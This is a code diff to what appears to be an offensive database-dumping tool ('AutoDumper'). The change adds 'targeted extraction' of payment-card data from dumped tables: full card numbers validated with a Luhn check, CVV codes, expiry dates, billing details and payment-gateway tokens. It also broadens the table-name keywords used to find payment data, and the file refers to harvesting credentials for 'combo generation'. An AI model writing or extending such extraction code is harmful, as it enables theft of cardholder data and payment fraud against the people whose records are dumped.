@@ -266,6 +266,27 @@ PASSWORD_COLUMNS = {
     'totp_secret', 'mfa_secret', 'two_factor_secret', 'recovery_key',
 }
 
+# v3.6.5: Card-related column names for targeted extraction
+CARD_COLUMNS = {
+    'card_number', 'cc_number', 'credit_card_number', 'creditcard', 'ccnum',
+    'cc_num', 'pan', 'primary_account_number', 'full_card_number', 'card_no',
+    'cardnum', 'payment_card_number', 'encrypted_card_number', 'tokenized_card_number',
+    'last4', 'cc_last4', 'card_last4', 'last_four', 'card_last_four', 'cc_last_four',
+    'cc_type', 'card_type', 'card_brand', 'card_network', 'card_scheme',
+    'card_category', 'card_level', 'card_product', 'card_variant',
+    'exp_date', 'expiry_date', 'expiration_date', 'exp_month', 'exp_year',
+    'expiry_month', 'expiry_year', 'expiration_month', 'expiration_year',
+    'card_exp_month', 'card_exp_year', 'cc_exp', 'cc_expiry',
+    'cardholder_name', 'card_holder', 'name_on_card', 'cc_name', 'card_name',
+    'billing_name', 'holder_name',
+    'cvv', 'cvc', 'cvv2', 'cvc2', 'security_code', 'card_cvv', 'card_cvc',
+    'billing_address', 'billing_address1', 'billing_address2',
+    'billing_city', 'billing_state', 'billing_zip', 'billing_postcode',
+    'billing_country', 'billing_phone', 'billing_email',
+    'payment_token', 'card_token', 'stripe_token', 'paypal_token',
+    'payment_method_id', 'customer_payment_id',
+}
+
 # Username/email column names for combo generation
 USERNAME_COLUMNS = {
     'username', 'user', 'login', 'user_login', 'user_name', 'name',
@@ -787,6 +808,33 @@ class AutoDumper:
                         for dl in DRIVERS_LICENSE_PATTERN.findall(val_str):
                             parsed.drivers_licenses.add(dl)
 
+                    # v3.6.5: Card column matching — flag card-related data from named columns
+                    if col_lower in CARD_COLUMNS:
+                        # This column is card-related — extract its value as potential card data
+                        clean_val = re.sub(r'[\s\-]', '', val_str)
+                        if re.match(r'^[3-6]\d{12,18}$', clean_val) and _luhn_check(clean_val):
+                            # Full card number found in a card-named column
+                            parsed.cards.append({
+                                col: val_str,
+                                '_source': f'card_col_{table_name}',
+                                '_column': col,
+                            })
+                        elif col_lower in ('cvv', 'cvc', 'cvv2', 'cvc2', 'security_code', 'card_cvv', 'card_cvc'):
+                            parsed.secrets.append({
+                                'type': 'cvv_exposed',
+                                'value': val_str,
+                                'table': table_name,
+                                'column': col,
+                                'source': 'card_column',
+                            })
+                        elif col_lower in ('payment_token', 'card_token', 'stripe_token', 'paypal_token', 'payment_method_id'):
+                            parsed.gateway_keys.append({
+                                'col': col,
+                                'value': val_str,
+                                'type': f'card_token_{col_lower}',
+                                'source': 'card_column',
+                            })
+
                     # Credit card scan — check every cell value against card patterns
                     for cc_pattern, cc_network in ALL_CC_PATTERNS:
                         for cc_match in cc_pattern.finditer(val_str):
@@ -1248,6 +1296,11 @@ class AutoDumper:
             'stripe', 'paypal', 'braintree', 'transaction',
             'checkout', 'vault', 'wallet', 'invoice',
             'secret', 'credential', 'api_key',
+            # v3.6.5: expanded card/payment table targeting
+            'order', 'purchase', 'charge', 'refund', 'receipt',
+            'cc_', 'cvv', 'pan', 'cardholder', 'expir',
+            'authorize', 'cybersource', 'adyen', 'worldpay', 'square',
+            'tokenize', 'payment_method', 'stored_card', 'card_on_file',
         }
         
         extra_tables = []
